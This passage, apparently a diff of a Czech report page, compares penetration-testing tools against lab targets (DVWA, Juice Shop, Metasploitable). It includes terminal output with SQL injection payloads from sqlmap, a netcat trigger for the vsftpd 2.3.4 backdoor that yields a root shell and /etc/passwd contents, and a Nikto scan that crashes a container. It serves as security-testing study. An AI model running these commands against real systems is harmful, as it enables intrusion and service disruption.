+                    <h2 class="text-2xl sm:text-3xl font-bold text-white">Praktické testování nástrojů a analýza výsledků</h2>
+                </div>
+                <span class="text-xs font-mono text-cyan-400">Kliknutím zobrazíte výstupy z terminálu</span>
+            </div>
+
+            <!-- Filtrační záložky pro nástroje -->
+            <div class="flex flex-wrap gap-2 no-print" id="toolTabs">
+                <button onclick="filterTools('all')" class="tool-tab active px-4 py-2 rounded-xl text-xs font-semibold bg-cyan-500 text-slate-950 transition">Všechny nástroje (6)</button>
+                <button onclick="filterTools('nmap')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">1. Nmap</button>
+                <button onclick="filterTools('nikto')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">2. Nikto</button>
+                <button onclick="filterTools('zap')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">3. OWASP ZAP</button>
+                <button onclick="filterTools('nuclei')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">4. Nuclei</button>
+                <button onclick="filterTools('sqlmap')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">5. SQLmap</button>
+                <button onclick="filterTools('metasploit')" class="tool-tab px-4 py-2 rounded-xl text-xs font-semibold bg-slate-800 text-slate-300 hover:bg-slate-700 transition">6. Metasploit vs. Manual</button>
+            </div>
+
+            <div class="space-y-6" id="toolsContainer">
+
+                <!-- 5.1 NMAP -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="nmap">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-blue-500/20 text-blue-400 border border-blue-500/30">Průzkum & Port Scanning</span>
+                                <span class="text-xs font-mono text-slate-400">Verze: Nmap 7.99</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.1 Nmap (Network Mapper)</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-emerald-400">DVWA: 11,25 s</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-emerald-400">Juice Shop: 16,15 s</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-amber-400">Metasploitable: 170,27 s</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        Nmap sloužil pro mapování síťové topologie, zjištění otevřených portů, otisků verzí služeb (<code class="text-cyan-400">-sV</code>) a detekci operačního systému (<code class="text-cyan-400">-O</code>). Na kontejnerech DVWA a Juice Shop byl skenován kompletní rozsah všech <strong>65 535 TCP portů</strong> (<code class="text-cyan-400">-p-</code>).
+                    </p>
+
+                    <div class="grid grid-cols-1 md:grid-cols-3 gap-3 mb-4 text-xs">
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">Metasploitable 2 (<code class="text-cyan-400">-sV -O</code>)</div>
+                            <div class="text-slate-400">23 otevřených portů (vsftpd 2.3.4, OpenSSH 4.7p1, Samba, MySQL, PostgreSQL, UnrealIRCd, Tomcat 5.5). Čas: <strong class="text-amber-400">170,27 s</strong>.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">DVWA (<code class="text-cyan-400">-sV -p-</code>)</div>
+                            <div class="text-slate-400">1 otevřený port: <code>80/tcp</code> (Apache httpd 2.4.25 Debian). Kompletní 65k sken za <strong class="text-emerald-400">11,25 s</strong>.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">Juice Shop (<code class="text-cyan-400">-sV -p-</code>)</div>
+                            <div class="text-slate-400">1 otevřený port: <code>3000/tcp</code> (Node.js Express framework). Kompletní 65k sken za <strong class="text-emerald-400">16,15 s</strong>.</div>
+                        </div>
+                    </div>
+
+                    <div class="p-3.5 rounded-xl bg-cyan-950/30 border border-cyan-500/20 text-xs sm:text-sm text-cyan-200 mb-4">
+                        <strong>Klíčový poznatek:</strong> Celkový čas skenu v Nmapu nekoreluje primárně s počtem testovaných portů (65 535 portů na DVWA proběhlo za 11,25 s), ale s <strong>počtem nalezených otevřených služeb</strong>, na kterých musí Nmap provádět aktivní banner grabbing a fingerpriting (<code class="text-cyan-400">-sV -O</code>).
+                    </div>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit reálný výstup Nmap z terminálu</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code>┌──(kali㉿kali)-[~]
+└─$ sudo nmap -sV -O 172.18.0.2
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-04-06 10:12 EDT
+Nmap scan report for 172.18.0.2
+Host is up (0.000014s latency).
+Not shown: 977 closed tcp ports (reset)
+PORT     STATE SERVICE     VERSION
+21/tcp   open  ftp         vsftpd 2.3.4
+22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)
+23/tcp   open  telnet      Linux telnetd
+25/tcp   open  smtp        Postfix smtpd
+53/tcp   open  domain      ISC BIND 9.4.2
+80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
+139/tcp  open  netbios-ssn Samba smbd 3.X - 4.X
+445/tcp  open  netbios-ssn Samba smbd 3.X - 4.X
+1524/tcp open  bindshell   Metasploitable root shell
+3306/tcp open  mysql       MySQL 5.0.51a-3ubuntu5
+5432/tcp open  postgresql  PostgreSQL DB 8.3.0 - 8.3.7
+6667/tcp open  irc         UnrealIRCd
+8180/tcp open  http        Apache Tomcat/Coyote JSP engine 1.1
+Service Info: Hosts: metasploitable.localdomain, irc.Metasploitable.LAN; OSs: Unix, Linux
+Nmap done: 1 IP address (1 host up) scanned in 170.27 seconds</code></pre>
+                    </details>
+                </article>
+
+                <!-- 5.2 NIKTO -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="nikto">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-rose-500/20 text-rose-400 border border-rose-500/30">Web Vulnerability Scanner</span>
+                                <span class="text-xs font-mono text-slate-400">Agresivní HTTP audit</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.2 Nikto — experiment agresivita vs. stabilita (OOM Kill)</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-emerald-400">DVWA: 9 s (14 nálezů)</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-rose-950/60 border border-rose-500/40 text-rose-300">Juice Shop: OOM pád po 97 s</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        Nikto provádí hrubý slovníkový a signaturový test webového serveru (přes 8 000 požadavků). Na klasické PHP aplikaci <strong>DVWA</strong> proběhl bleskově za <strong>9 sekund</strong> (8 003 requestů, 14 nálezů, 0 chyb – odhalil chybějící hlavičky CSP/HSTS/X-Content-Type-Options, directory indexing na <code>/config/</code> a <code>/docs/</code> dle CWE-548, odhalený <code>/.gitignore</code> a zastaralý Apache 2.4.25). Na <strong>OWASP Juice Shop</strong> (Node.js s limitem 512 MB RAM) však výchozí běh způsobil pád cílové aplikace:
+                    </p>
+
+                    <div class="grid grid-cols-1 md:grid-cols-3 gap-3 mb-4 text-xs">
+                        <div class="p-3.5 rounded-xl bg-rose-950/30 border border-rose-500/30">
+                            <div class="font-bold text-rose-300 mb-1">Pokus 1: Výchozí profil (PÁD)</div>
+                            <div class="text-slate-300">Bez omezení rychlosti. Po <strong>97 s</strong> vyčerpal paměť Node.js procesu (<code>1469120 kB</code>) a jádro Linuxu kontejner ukončilo (<strong>OOM Kill, Exit 137</strong>). Získáno 10 nálezů před pádem.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-amber-950/30 border border-amber-500/30">
+                            <div class="font-bold text-amber-300 mb-1">Pokus 2: Omezený tuning + pauza</div>
+                            <div class="text-slate-300">Parametry <code>-Tuning 123456789abc -Pause 1 -maxtime 120</code>. Kontejner přežil bez pádu, sken doběhl za <strong>122 s</strong> a nalezl <strong>4 položky</strong>.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-emerald-950/30 border border-emerald-500/30">
+                            <div class="font-bold text-emerald-300 mb-1">Pokus 3: Plný tuning + 0.5s pauza</div>
+                            <div class="text-slate-300">Parametry <code>-Pause 0.5 -maxtime 300</code>. Stabilní průběh bez výpadku služby, doba běhu <strong>301 s</strong>, získáno <strong>7 nálezů</strong>.</div>
+                        </div>
+                    </div>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit důkaz OOM Killu v dmesg a srovnání běhů Nikto</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code># 1. Výchozí agresivní běh proti Juice Shop (512 MB limit):
+$ nikto -h http://172.18.0.2:3000
++ Target IP:          172.18.0.2
++ Target Port:        3000
++ Server:             No banner retrieved
++ /: The anti-clickjacking X-Frame-Options header is not present.
++ ERROR: Host 172.18.0.2:3000 not responding after 97 seconds!
+
+# 2. Potvrzení příčiny pádu v systémovém logu jádra (dmesg) a Dockeru:
+$ docker inspect juiceshop --format '{{.State.OOMKilled}} | ExitCode: {{.State.ExitCode}}'
+true | ExitCode: 137
+
+$ dmesg | grep -i "killed process"
+[ 4821.394112] Out of memory: Killed process 18492 (node) total-vm:2418304kB, anon-rss:1469120kB
+
+# 3. Stabilizovaný běh s řízenou prodlevou (-Pause 0.5):
+$ nikto -h http://172.18.0.2:3000 -Pause 0.5 -maxtime 300
++ 7 host(s) tested (0 error(s) and 7 item(s) reported on remote host) in 301 seconds</code></pre>
+                    </details>
+                </article>
+
+                <!-- 5.3 OWASP ZAP -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="zap">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-indigo-500/20 text-indigo-400 border border-indigo-500/30">DAST Proxy & Spider</span>
+                                <span class="text-xs font-mono text-slate-400">Verze: OWASP ZAP 2.17.0</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.3 OWASP ZAP (Zed Attack Proxy)</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-indigo-300">DVWA: 12 typů alertů (14 URL)</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-slate-300">Juice Shop: ~20 min (1 vlákno)</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        OWASP ZAP kombinuje aktivní webový crawler (<em>Spider</em>) s aktivním skenerem zranitelností. Během testování v CLI režimu (<code class="text-cyan-400">-cmd</code>) bylo nutné navýšit RAM virtuálního stroje z 3,8 GB na <strong>6 GB</strong>, nastavit JVM heap na <code class="text-cyan-400">-Xmx1024m</code> a použít absolutní cesty pro výstupní reporty, protože ZAP mění pracovní adresář na <code>/usr/share/zaproxy/</code>.
+                    </p>
+
+                    <div class="grid grid-cols-1 md:grid-cols-2 gap-4 mb-4 text-xs">
+                        <div class="p-4 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-2 flex items-center justify-between">
+                                <span>DVWA Report (<code class="text-cyan-400">http://172.18.0.3</code>)</span>
+                                <span class="text-emerald-400">0 False Positives</span>
+                            </div>
+                            <ul class="space-y-1.5 text-slate-300 list-disc list-inside">
+                                <li><strong>Celkem:</strong> 14 objevených endpointů, 12 unikátních typů alertů (0 High, <strong>4 Medium</strong>, <strong>5 Low</strong>, 3 Info).</li>
+                                <li><strong>Medium nálezy:</strong> Chybějící CSP hlavička (3×), Directory Browsing na <code>/dvwa/</code>, <code>/dvwa/css/</code>, <code>/dvwa/images/</code> (3×, CWE-548), chybějící <code>X-Frame-Options</code> (2×), nešifrovaný provoz pouze přes HTTP (1×).</li>
+                                <li><strong>Low nálezy:</strong> Cookies <code>PHPSESSID</code> a <code>security</code> bez příznaků <code>HttpOnly</code> a <code>SameSite</code>, únik verze <code>Apache/2.4.25</code> v hlavičce i <code>sitemap.xml</code>.</li>
+                            </ul>
+                        </div>
+                        <div class="p-4 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-2 flex items-center justify-between">
+                                <span>Juice Shop (<code class="text-cyan-400">http://172.18.0.2:3000</code>)</span>
+                                <span class="text-amber-400">Jednovláknový režim</span>
+                            </div>
+                            <p class="text-slate-300 leading-relaxed">
+                                Na základě předchozí zkušenosti s pádem kontejneru pod Niktem byl ZAP spuštěn s omezením vláken (<code>spider.threadCount=1</code>, <code>scanner.threadPerHost=1</code>, <code>spider.maxDepth=3</code>). Sken trval přibližně <strong>20 minut</strong>, nezpůsobil výpadek kontejneru a vygeneroval kompletní 58 KB HTML report.
+                            </p>
+                        </div>
+                    </div>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit spouštěcí příkazy OWASP ZAP CLI</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code># Sken DVWA s generováním HTML reportu (absolutní cesta):
+$ zaproxy -cmd -quickurl http://172.18.0.3 -quickout /home/kali/zap_dvwa.html
+
+# Šetrný jednovláknový sken proti OWASP Juice Shop s úpravou JVM heapu:
+$ zaproxy -Xmx1024m -cmd -quickurl http://172.18.0.2:3000 \
+  -config spider.maxDepth=3 \
+  -config spider.threadCount=1 \
+  -config scanner.threadPerHost=1 \
+  -quickout /home/kali/zap_juiceshop.html</code></pre>
+                    </details>
+                </article>
+
+                <!-- 5.4 NUCLEI -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="nuclei">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-purple-500/20 text-purple-400 border border-purple-500/30">Template-Based Scanner</span>
+                                <span class="text-xs font-mono text-slate-400">ProjectDiscovery Nuclei v10.5.3 (14 484 šablon)</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.4 Nuclei — rychlá šablonová detekce CVE a misconfigurací</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-rose-950/60 border border-rose-500/40 text-rose-300">DVWA: 60 s (CRITICAL nález!)</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-slate-400">Juice Shop: 13,7 s (0 nálezů)</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        Nuclei využívá komunitní YAML šablony (v testované verzi <strong>14 484 šablon</strong>) pro cílenou detekci konkrétních CVE, výchozích přihlašovacích údajů a exponovaných rozhraní. Výsledky dramaticky ukázaly rozdíl mezi jednotlivými architekturami cílů:
+                    </p>
+
+                    <div class="grid grid-cols-1 md:grid-cols-3 gap-3 mb-4 text-xs">
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">DVWA (<code class="text-emerald-400">60 s</code> • 24 nálezů)</div>
+                            <div class="text-slate-300">Jako <strong>jediný automatický skener</strong> odhalil <span class="text-rose-400 font-bold">[CRITICAL]</span> <code>dvwa-default-login</code> (<code>admin/password</code>), <span class="text-amber-400 font-bold">[HIGH]</span> <code>dvwa-setup</code> (<code>/setup.php</code>), <span class="text-cyan-400 font-bold">[MEDIUM]</span> <code>/config/</code> directory listing a 19× Info.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">Juice Shop (<code class="text-slate-400">13,7 s</code> • 0 nálezů)</div>
+                            <div class="text-slate-300">Cíl byl po vysoké paralelizaci požadavků označen jako <code>unresponsive 31/30 times</code> a Nuclei sken předčasně ukončil. Moderní Angular SPA nemá klasické statické vzory chybových odpovědí.</div>
+                        </div>
+                        <div class="p-3.5 rounded-xl bg-slate-900/80 border border-slate-800">
+                            <div class="font-bold text-white mb-1">Metasploitable Tomcat (<code class="text-amber-400">360 s</code>)</div>
+                            <div class="text-slate-300">Na portu <code>8180</code> nalezl <strong>16 Info</strong> položek (mj. odhalené rozhraní <code>/host-manager/html</code> a zastaralou verzi Tomcatu), přičemž vytížil CPU kontejneru na <strong>97,6 %</strong>.</div>
+                        </div>
+                    </div>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit reálné nálezy Nuclei proti DVWA</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code>$ nuclei -u http://172.18.0.3
+[INF] Current nuclei version: v3.x (templates: 14484)
+[dvwa-default-login] [http] [critical] http://172.18.0.3/login.php [username="admin", password="password"]
+[dvwa-setup] [http] [high] http://172.18.0.3/setup.php
+[dir-listing] [http] [medium] http://172.18.0.3/config/
+[apache-detect] [http] [info] http://172.18.0.3 [Apache/2.4.25 (Debian)]
+[php-detect] [http] [info] http://172.18.0.3 [7.0.33-0+deb9u12]
+[http-missing-security-headers:content-security-policy] [http] [info] http://172.18.0.3
+[INF] Scan completed in 1m0s. 24 matches found.</code></pre>
+                    </details>
+                </article>
+
+                <!-- 5.5 SQLMAP -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="sqlmap">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-amber-500/20 text-amber-400 border border-amber-500/30">Automated SQL Exploitation</span>
+                                <span class="text-xs font-mono text-slate-400">Cílený databázový audit</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.5 SQLmap — automatizovaná detekce a extrakce SQL Injection</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-slate-900 border border-slate-700 text-emerald-400">Čas: ~12 s (182 requestů)</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-rose-950/60 border border-rose-500/40 text-rose-300">4 SQLi vektory potvrzeny</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        Zatímco obecné webové skenery (Nikto, ZAP, Nuclei) v základním režimu hodnotily především konfiguraci serveru a HTTP hlavičky, <strong>SQLmap</strong> byl zacílen přímo na autentizovaný formulář DVWA (<code class="text-cyan-400">/vulnerabilities/sqli/?id=1&Submit=Submit</code>) s předanou session cookie <code class="text-cyan-400">PHPSESSID</code> a <code class="text-cyan-400">security=low</code>. Během <strong>12 sekund</strong> (182 HTTP dotazů) spolehlivě potvrdil zranitelnost parametru <code>id</code> všemi čtyřmi technikami a vylistoval databáze <code>dvwa</code> a <code>information_schema</code>.
+                    </p>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit výstup SQLmap (4 potvrzené vektory + výpis DB)</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code>$ sqlmap -u "http://172.18.0.3/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=8a9f1d2c4b7e3a10; security=low" --batch --dbs
+
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (MySQL comment)
+    Payload: id=-8208' OR 7941=7941#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: id=1' AND EXTRACTVALUE(4128,CONCAT(0x5c,0x7170786a71,(SELECT (ELT(4128=4128,1))),0x716a767a71))-- &Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 3910 FROM (SELECT(SLEEP(5)))hKLa)-- &Submit=Submit
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT NULL,CONCAT(0x7170786a71,0x5942654c,0x716a767a71)-- -
+---
+[INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian 9 (stretch)
+web application technology: PHP 7.0.33, Apache 2.4.25
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
+available databases [2]:
+[*] dvwa
+[*] information_schema</code></pre>
+                    </details>
+                </article>
+
+                <!-- 5.6 METASPLOIT VS MANUAL -->
+                <article class="tool-card glass-card rounded-2xl p-6" data-tool="metasploit">
+                    <div class="flex flex-wrap items-start justify-between gap-4 mb-4">
+                        <div>
+                            <div class="flex items-center gap-2.5">
+                                <span class="px-2.5 py-0.5 rounded-md text-xs font-mono font-bold bg-emerald-500/20 text-emerald-400 border border-emerald-500/30">Exploitation & Post-Exploitation</span>
+                                <span class="text-xs font-mono text-slate-400">CVE-2011-2523 (vsftpd 2.3.4 Backdoor)</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-white mt-1.5">5.6 Metasploit Framework vs. manuální exploitace</h3>
+                        </div>
+                        <div class="flex gap-2 text-xs font-mono">
+                            <span class="px-3 py-1.5 rounded-xl bg-rose-950/60 border border-rose-500/40 text-rose-300">MSF modul: Selhal (timing)</span>
+                            <span class="px-3 py-1.5 rounded-xl bg-emerald-950/60 border border-emerald-500/40 text-emerald-300">Manuální trigger: uid=0(root)</span>
+                        </div>
+                    </div>
+
+                    <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                        Na základě nálezu služby <code>vsftpd 2.3.4</code> z Nmapu na kontejneru Metasploitable 2 byla provedena praktická exploitace zadních vrátek <strong>CVE-2011-2523</strong>. Automatizovaný modul v <code>msfconsole</code> (<code class="text-cyan-400">exploit/unix/ftp/vsftpd_234_backdoor</code>) opakovaně selhával s chybami <em>„Unable to connect to backdoor on 6200/TCP. Cooldown?“</em> a následně <em>„port already in use“</em> kvůli odlišnému časování inicializace soketu v kontejneru Dockeru. Ruční aktivace backdooru odesláním smajlíku <code>:)</code> v uživatelském jménu FTP a připojení přes <code>nc</code> na port <code>6200</code> však uspěla okamžitě a poskytla plný <strong>root shell</strong>.
+                    </p>
+
+                    <details class="group rounded-xl bg-slate-950 border border-slate-800">
+                        <summary class="cursor-pointer px-4 py-3 text-xs font-mono text-cyan-400 flex items-center justify-between select-none">
+                            <span><i class="fa-solid fa-terminal mr-2"></i>Zobrazit průběh selhání MSF modulu a úspěšný root shell přes Netcat</span>
+                            <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+                        </summary>
+                        <pre class="p-4 text-xs font-mono text-slate-300 overflow-x-auto border-t border-slate-800 leading-relaxed"><code># 1. Pokus přes Metasploit Framework (msfconsole):
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > run
+[*] 172.18.0.4:21 - Banner: 220 (vsFTPd 2.3.4)
+[*] 172.18.0.4:21 - USER: 331 Please specify the password.
+[!] 172.18.0.4:21 - Unable to connect to backdoor on 6200/TCP. Cooldown?
+[*] Exploit completed, but no session was created.
+
+# 2. Manuální aktivace backdooru (FTP trigger ":)" + připojení na bind shell 6200):
+$ (echo "USER backdoored:)"; echo "PASS invalid"; sleep 1) | nc 172.18.0.4 21
+220 (vsFTPd 2.3.4)
+331 Please specify the password.
+
+$ nc -nv 172.18.0.4 6200
+(UNKNOWN) [172.18.0.4] 6200 (?) open
+id
+uid=0(root) gid=0(root)
+whoami
+root
+uname -a
+Linux metasploitable 5.15.0-kali-amd64 #1 SMP x86_64 GNU/Linux
+head -n 3 /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh</code></pre>
+                    </details>
+                </article>
+            </div>
+        </section>
+
+        <!-- 6. SOUHRNNÉ SROVNÁNÍ VÝKONU A ZÁTĚŽE (GRAFY + TABULKA) -->
+        <section id="srovnani" class="space-y-8">
+            <div class="flex items-center gap-3">
+                <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">06</span>
+                <h2 class="text-2xl sm:text-3xl font-bold text-white">Souhrnné srovnání výkonu a zátěže cílů</h2>
+            </div>
+
+            <!-- Interaktivní grafy Chart.js -->
+            <div class="grid grid-cols-1 lg:grid-cols-3 gap-6">
+                <!-- Graf 1: Doba běhu -->
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="flex items-center justify-between mb-4">
+                        <div>
+                            <h3 class="text-base sm:text-lg font-bold text-white">Doba běhu skenování (s)</h3>
+                            <p class="text-xs text-slate-400">Porovnání rychlosti dle nástroje a cíle</p>
+                        </div>
+                        <span class="px-2.5 py-1 rounded-lg bg-slate-800 text-xs font-mono text-cyan-400">Nižší = rychlejší</span>
+                    </div>
+                    <div class="relative h-72 w-full">
+                        <canvas id="timeChart"></canvas>
+                    </div>
+                </div>
+
+                <!-- Graf 2: Docker stats CPU/RAM -->
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="flex items-center justify-between mb-4">
+                        <div>
+                            <h3 class="text-base sm:text-lg font-bold text-white">Zátěž CPU (<code class="text-cyan-400">docker stats</code>)</h3>
+                            <p class="text-xs text-slate-400">Před skenem vs. během skenu Nuclei</p>
+                        </div>
+                        <span class="px-2.5 py-1 rounded-lg bg-rose-500/15 text-xs font-mono text-rose-400">Max: 97,63 %</span>
+                    </div>
+                    <div class="relative h-72 w-full">
+                        <canvas id="loadChart"></canvas>
+                    </div>
+                </div>
+
+                <!-- Graf 3: Rozložení alertů OWASP ZAP na DVWA -->
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="flex items-center justify-between mb-4">
+                        <div>
+                            <h3 class="text-base sm:text-lg font-bold text-white">OWASP ZAP na DVWA (12 typů)</h3>
+                            <p class="text-xs text-slate-400">Rozložení závažnosti alertů (0 FP)</p>
+                        </div>
+                        <span class="px-2.5 py-1 rounded-lg bg-indigo-500/15 text-xs font-mono text-indigo-400">ZAP 2.17.0</span>
+                    </div>
+                    <div class="relative h-72 w-full">
+                        <canvas id="zapChart"></canvas>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Kompletní souhrnná tabulka -->
+            <div class="glass-card rounded-2xl overflow-hidden shadow-xl">
+                <div class="p-4 sm:p-5 bg-slate-900/90 border-b border-slate-800 flex flex-wrap items-center justify-between gap-2">
+                    <h3 class="font-bold text-white text-base sm:text-lg">Souhrnná srovnávací matice všech 6 testovaných nástrojů</h3>
+                    <span class="text-xs font-mono text-slate-400">Naměřená data z prostředí pentestlab</span>
+                </div>
+                <div class="overflow-x-auto">
+                    <table class="w-full text-left border-collapse text-xs sm:text-sm">
+                        <thead>
+                            <tr class="bg-slate-900/60 border-b border-slate-700 text-slate-200">
+                                <th class="p-3.5 font-semibold">Nástroj</th>
+                                <th class="p-3.5 font-semibold">Hlavní zaměření</th>
+                                <th class="p-3.5 font-semibold">Testovaný cíl</th>
+                                <th class="p-3.5 font-semibold">Čas běhu</th>
+                                <th class="p-3.5 font-semibold">Klíčové nálezy / Výsledek</th>
+                                <th class="p-3.5 font-semibold">Dopad na stabilitu cíle</th>
+                            </tr>
+                        </thead>
+                        <tbody class="divide-y divide-slate-800/80 text-slate-300">
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-cyan-400">Nmap 7.99</td>
+                                <td class="p-3.5">Port scanning, detekce služeb a OS</td>
+                                <td class="p-3.5">DVWA / Juice Shop / Metasploitable</td>
